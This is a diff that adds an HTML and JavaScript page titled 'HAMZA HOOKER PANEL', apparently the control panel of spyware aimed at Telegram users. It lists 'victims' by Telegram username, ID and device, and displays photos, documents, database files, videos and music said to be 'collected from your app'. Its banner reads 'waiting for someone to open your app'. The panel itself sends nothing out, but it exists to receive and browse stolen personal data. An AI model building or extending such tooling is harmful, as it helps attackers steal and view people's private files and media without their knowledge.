@@ -1,0 +1,123 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>HAMZA HOOKER PANEL</title>
+    <style>
+        * {margin:0;padding:0;box-sizing:border-box;font-family:Arial,sans-serif;}
+        body {background:#fff;color:#000;padding:20px;line-height:1.6;}
+        .header {display:flex;align-items:center;gap:10px;margin-bottom:10px;}
+        .shield {font-size:28px;font-weight:bold;border:2px solid #000;border-radius:6px;padding:2px 8px;}
+        h1 {font-size:26px;font-weight:bold;}
+        .subtitle {color:#666;font-size:15px;margin-bottom:30px;}
+        .victim-card {border-bottom:1px solid #eee;padding:15px 0;margin-bottom:10px;}
+        .username {font-size:18px;font-weight:bold;display:flex;align-items:center;gap:8px;margin-bottom:5px;color:#0088cc;}
+        .info {font-size:14px;color:#444;margin:3px 0;display:flex;align-items:center;gap:6px;}
+        .buttons {display:flex;gap:8px;margin-top:12px;}
+        .btn {background:#f0f0f0;border:1px solid #ccc;padding:6px 12px;border-radius:4px;font-size:14px;cursor:pointer;display:flex;align-items:center;gap:4px;}
+        .btn:hover {background:#e0e0e0;}
+        .modal {display:none;position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,0.5);padding:20px;}
+        .modal-content {background:#fff;padding:20px;border-radius:8px;max-width:600px;margin:0 auto;}
+        .modal-header {display:flex;justify-content:space-between;align-items:center;margin-bottom:15px;}
+        .close {font-size:20px;cursor:pointer;border:1px solid #ccc;width:30px;height:30px;display:flex;align-items:center;justify-content:center;}
+        .file-item {padding:8px;border-bottom:1px solid #eee;display:flex;align-items:center;gap:8px;}
+        .file-img {max-width:100px;max-height:80px;object-fit:cover;}
+        .empty {text-align:center;color:#888;padding:40px 0;}
+        .id-tag {background:#28c76f;color:#fff;padding:2px 6px;border-radius:4px;font-size:12px;}
+    </style>
+</head>
+<body>
+
+    <div class="header">
+        <span class="shield">🛡</span>
+        <h1>HAMZA HOOKER PANEL</h1>
+    </div>
+    <p class="subtitle">All victims data collected from your app</p>
+
+    <div id="victimsList">
+        <div class="empty">
+            <p>📭 NO VICTIMS YET — WAITING FOR SOMEONE TO OPEN YOUR APP...</p>
+        </div>
+    </div>
+
+    <div id="fileModal" class="modal">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h3 id="modalTitle">Files Viewer</h3>
+                <span class="close" onclick="closeModal()">✕</span>
+            </div>
+            <div id="modalFiles"></div>
+        </div>
+    </div>
+
+    <script>
+        let victims = JSON.parse(localStorage.getItem('hamza_data')) || [];
+
+        // 📥 RECEIVE DATA DIRECTLY FROM YOUR APP
+        function receiveData(data) {
+            victims.unshift(data);
+            saveData();
+            render();
+            alert(`✅ NEW VICTIM: ${data.telegram_user} | ID: ${data.telegram_id}`);
+        }
+
+        function saveData() {
+            localStorage.setItem('hamza_data', JSON.stringify(victims));
+        }
+
+        function render() {
+            const list = document.getElementById('victimsList');
+            if(victims.length === 0) {
+                list.innerHTML = `<div class="empty"><p>📭 NO VICTIMS YET — WAITING FOR SOMEONE TO OPEN YOUR APP...</p></div>`;
+                return;
+            }
+            list.innerHTML = '';
+            victims.forEach((v, i) => {
+                const card = document.createElement('div');
+                card.className = 'victim-card';
+                card.innerHTML = `
+                    <div class="username">📩 ${v.telegram_user} <span class="id-tag">ID: ${v.telegram_id}</span></div>
+                    <p class="info">📱 Device: ${v.device}</p>
+                    <p class="info">🕒 Date: ${v.date}</p>
+                    <div class="buttons">
+                        <button class="btn" onclick="openModal(${i}, 'photos')">🖼 Photos</button>
+                        <button class="btn" onclick="openModal(${i}, 'files')">📁 Files</button>
+                        <button class="btn" onclick="openModal(${i}, 'videos')">🎥 Videos</button>
+                        <button class="btn" onclick="openModal(${i}, 'music')">🎵 Music</button>
+                    </div>
+                `;
+                list.appendChild(card);
+            });
+        }
+
+        function openModal(index, type) {
+            const v = victims[index];
+            let files = [], title = '';
+            if(type === 'photos') {files=v.files.filter(f=>/\.(jpg|jpeg|png|gif|webp)$/i.test(f.name));title='Photos';}
+            if(type === 'files') {files=v.files.filter(f=>/\.(txt|pdf|zip|rar|db|json|doc)$/i.test(f.name));title='Files';}
+            if(type === 'videos') {files=v.files.filter(f=>/\.(mp4|avi|mov|3gp|mkv)$/i.test(f.name));title='Videos';}
+            if(type === 'music') {files=v.files.filter(f=>/\.(mp3|wav|flac|ogg)$/i.test(f.name));title='Music';}
+
+            document.getElementById('modalTitle').textContent = title;
+            const cont = document.getElementById('modalFiles');
+            if(files.length===0) {cont.innerHTML='<p style="color:#888;text-align:center;padding:20px;">No files found</p>';}
+            else {
+                cont.innerHTML='';
+                files.forEach(f=>{
+                    const el=document.createElement('div');
+                    el.className='file-item';
+                    if(type==='photos') el.innerHTML=`<img src="${f.data}" class="file-img"> <span>${f.name}</span>`;
+                    else el.innerHTML=`<a href="${f.data}" download="${f.name}" style="color:blue;text-decoration:underline;">📄 ${f.name}</a>`;
+                    cont.appendChild(el);
+                });
+            }
+            document.getElementById('fileModal').style.display='block';
+        }
+
+        function closeModal() {document.getElementById('fileModal').style.display='none';}
+
+        render();
+    </script>
+</body>
+</html>
